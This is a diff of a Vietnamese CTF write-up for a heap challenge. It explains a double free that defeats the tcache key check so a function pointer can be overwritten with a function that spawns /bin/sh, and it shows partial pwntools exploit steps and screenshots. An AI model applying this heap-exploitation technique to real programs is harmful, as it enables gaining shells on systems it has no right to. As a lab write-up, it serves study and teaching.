@@ -78,14 +78,23 @@ Hàm `human_sound()` gọi system('/bin/sh').
 
 Ý tưởng là dùng `Double free` để tạo ra 2 con trỏ cùng chứa 1 địa chỉ chunk. Dùng con trỏ feedback ghi đè `human_sound` lên `pet_list->sound`. Sau đó, con trỏ `pet_list[1]` gọi hàm `play_sound`.
 
-- Double free:
+-Thực hiện Double free:
 
-
-      p.sendlineafter(b'>',b'1')
+      p.sendlineafter(b'>',b'1')      //add_pet(v6)
       p.sendlineafter(b'Index:',b'0')
       p.sendlineafter(b'>',b'2')
       p.sendlineafter(b'Name:',b'nyan')
       p.sendlineafter(b'Age:',b'1')
 
+      p.sendlineafter(b'>',b'3')         //free lần 1
+      p.sendlineafter(b'Index:',b'0')
 
+<img width="660" height="187" alt="image" src="https://github.com/user-attachments/assets/9832312a-57a9-47e4-9aa2-6844b4787311" />
 
+Lúc này sau khi free lần 1 thì có thể thấy trong chunk đã ghi 1 key vào để kiểm tra Double free. Key này lại nằm ngày vị trí của sound mà chúng ta có thể thay đổi bằng `change_type(v6)`
+
+      p.sendlineafter(b'>',b'2')         //đổi key
+      p.sendlineafter(b'Index:',b'0')
+      p.sendlineafter(b'>',b'2')
+
+<img width="813" height="187" alt="image" src="https://github.com/user-attachments/assets/f9d98af9-52b6-43a9-acbe-bedbb26cf29a" />
